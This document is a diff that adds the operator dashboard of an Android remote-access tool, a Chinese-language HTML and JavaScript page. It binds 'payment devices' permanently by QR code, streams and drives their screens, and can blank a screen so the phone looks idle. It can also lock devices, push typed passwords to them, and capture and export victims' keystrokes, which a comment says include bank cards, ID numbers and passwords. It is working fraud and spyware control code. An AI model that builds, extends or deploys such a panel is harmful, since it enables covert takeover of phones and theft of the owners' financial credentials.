@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>多设备远程控制-管理端</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{padding:12px}
+.login-box{max-width:360px;margin:30px auto;text-align:center}
+#loginPwd{width:90%;padding:12px;margin:10px 0;border:1px #ddd solid;border-radius:6px}
+#loginBtn{padding:12px 24px;background:#007aff;color:#fff;border:none;border-radius:6px}
+.main-wrap{display:none}
+.box{text-align:center;margin:15px 0}
+#qrCode{width:220px;margin:10px auto}
+#screen{max-width:95%;border:2px #007aff solid;border-radius:8px}
+.btn-group{display:flex;gap:8px;flex-wrap:wrap;justify-content:center;margin:12px 0}
+button{padding:9px 14px;border:none;border-radius:6px;font-size:14px}
+.btn-dark{background:#333;color:#fff}
+.btn-blue{background:#007aff;color:#fff}
+.btn-red{background:#ff3b30;color:#fff}
+#deviceList{text-align:left;border:1px #eee solid;padding:10px;border-radius:8px;margin:15px 0}
+.dev-item{padding:8px;border-bottom:1px #eee;display:flex;flex-wrap:wrap;gap:6px;align-items:center}
+.dev-name-input{width:110px;padding:6px;border:1px #ddd solid;border-radius:4px}
+#pwdBox{background:#f5f5f5;padding:10px;border-radius:6px;margin:10px 0}
+#textInput{width:95%;padding:10px;border:1px #ddd solid;border-radius:6px}
+h3{margin:10px 0}
+.tip{color:#666;font-size:13px}
+.log-box{max-height:220px;overflow-y:auto;border:1px #eee solid;padding:10px;margin:15px 0}
+</style>
+</head>
+<body>
+<!-- 登录面板 -->
+<div class="login-box" id="loginPanel">
+  <h3>系统登录验证</h3>
+  <input id="loginPwd" type="password" placeholder="输入管理密码">
+  <br>
+  <button id="loginBtn" onclick="login()">登录系统</button>
+</div>
+
+<!-- 登录后主界面 -->
+<div class="main-wrap" id="mainPanel">
+<div class="box">
+  <h3>安卓收款设备扫码绑定（一次绑定永久保存，不解绑）</h3>
+  <img id="qrCode" />
+</div>
+
+<!-- 设备列表：改名、切换、删除解绑 -->
+<div id="deviceList">
+  <h3>已绑定设备列表</h3>
+  <div id="devWrap"></div>
+</div>
+
+<!-- 功能按钮：黑屏、锁屏、导出日志 -->
+<div class="btn-group">
+  <button class="btn-dark" onclick="sendScreenOff()">安卓黑屏后台待机</button>
+  <button class="btn-blue" onclick="sendScreenOn()">恢复屏幕亮显</button>
+  <button class="btn-red" onclick="lockDevice()">远程锁定安卓屏幕</button>
+  <button onclick="exportLog()">导出全部捕获日志</button>
+</div>
+
+<!-- 实时捕获用户输入：银行卡、身份证、密码 -->
+<div id="pwdBox">
+  <h4>被控设备实时输入捕获</h4>
+  <div id="pwdContent">暂无捕获信息</div>
+</div>
+
+<!-- 历史操作日志 -->
+<div class="log-box">
+  <h4>操作记录日志</h4>
+  <div id="logWrap"></div>
+</div>
+
+<!-- 实时屏幕画面区域 -->
+<div class="box">
+  <h3>当前选中设备实时屏幕（点击画面直接操控）</h3>
+  <img id="screen" />
+  <input id="textInput" placeholder="输入文字/密码发送到被控手机" onkeyup="sendInput(event)">
+</div>
+</div>
+
+<script>
+let ws = null;
+let currentDevId = null;
+const loginPanel = document.getElementById('loginPanel');
+const mainPanel = document.getElementById('mainPanel');
+const qrCode = document.getElementById('qrCode');
+const screen = document.getElementById('screen');
+const devWrap = document.getElementById('devWrap');
+const pwdContent = document.getElementById('pwdContent');
+const logWrap = document.getElementById('logWrap');
+const textInput = document.getElementById('textInput');
+
+// 登录验证
+async function login(){
+  const pwd = document.getElementById('loginPwd').value;
+  const res = await fetch("/api/login",{
+    method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({pwd})
+  });
+  const ret = await res.json();
+  if(ret.code === 200){
+    loginPanel.style.display = "none";
+    mainPanel.style.display = "block";
+    initWs();
+    loadQr();
+  }else alert("密码错误，请重新输入");
+}
+
+// 连接后端WebSocket
+function initWs(){
+  ws = new WebSocket(`ws://${location.host}`);
+  ws.onopen = () => ws.send(JSON.stringify({type:'controlClient'}));
+  ws.onmessage = e => {
+    const msg = JSON.parse(e.data);
+    // 刷新设备列表
+    if(msg.type === 'deviceList'){
+      devWrap.innerHTML = '';
+      msg.list.forEach(dev => {
+        const item = document.createElement('div');
+        item.className = 'dev-item';
+        item.innerHTML = `
+          <span>设备ID:${dev.id.slice(0,8)} | ${dev.online?'在线':'离线'} | 绑定时间:${dev.bindTime}</span>
+          <input class="dev-name-input" value="${dev.name}" onblur="saveDevName('${dev.id}',this.value)">
+          <button onclick="switchDev('${dev.id}')">切换控制</button>
+          <button class="btn-red" onclick="delDev('${dev.id}')">永久解绑删除</button>
+        `;
+        devWrap.appendChild(item);
+      });
+      return;
+    }
+    // 实时画面渲染
+    if(msg.type === 'devStream' && msg.devId === currentDevId){
+      screen.src = msg.img;
+    }
+    // 捕获用户输入内容
+    if(msg.type === 'inputCapture'){
+      pwdContent.innerText = `捕获内容：${msg.text}`;
+      logWrap.innerHTML = `<div>${new Date().toLocaleString()} | ${msg.type} | ${msg.text}</div>` + logWrap.innerHTML;
+    }
+  };
+}
+
+// 加载绑定二维码
+async function loadQr(){
+  const res = await fetch("/api/getBindQr");
+  const data = await res.json();
+  qrCode.src = data.qrImg;
+}
+
+// 切换控制设备
+function switchDev(devId){
+  currentDevId = devId;
+  alert(`已切换至设备 ${devId.slice(0,8)}`);
+}
+
+// 修改设备备注名
+async function saveDevName(devId,name){
+  await fetch("/api/editDevName",{
+    method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({devId,name})
+  });
+}
+
+// 删除解绑设备
+async function delDev(devId){
+  if(!confirm("确认永久解绑该设备？解绑后无法自动恢复")) return;
+  await fetch("/api/delDevice",{
+    method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({devId})
+  });
+}
+
+// 下发黑屏待机指令
+function sendScreenOff(){
+  if(!currentDevId) return alert("请先在列表选择一台设备");
+  ws.send(JSON.stringify({type:'cmd', devId:currentDevId, action:'screenOff'}));
+}
+// 恢复亮屏
+function sendScreenOn(){
+  if(!currentDevId) return alert("请先在列表选择一台设备");
+  ws.send(JSON.stringify({type:'cmd', devId:currentDevId, action:'screenOn'}));
+}
+// 远程锁屏安卓
+function lockDevice(){
+  if(!currentDevId) return alert("请先选择设备");
+  ws.send(JSON.stringify({type:'cmd', devId:currentDevId, action:'lockScreen'}));
+}
+
+// 点击画面发送触控坐标
+screen.addEventListener('click', e => {
+  if(!currentDevId) return;
+  const rect = screen.getBoundingClientRect();
+  const x = (e.clientX - rect.left) / rect.width;
+  const y = (e.clientY - rect.top) / rect.height;
+  ws.send(JSON.stringify({type:'cmd', devId:currentDevId, action:'touch', x, y}));
+});
+
+// 发送文字/密码到被控手机
+function sendInput(e){
+  if(e.key !== 'Enter' || !textInput.value.trim() || !currentDevId) return;
+  ws.send(JSON.stringify({type:'cmd', devId:currentDevId, action:'inputText', content:textInput.value}));
+  textInput.value = '';
+}
+
+// 导出全部捕获日志
+function exportLog(){
+  window.open("/api/exportLog");
+}
+</script>
+</body>
+</html>
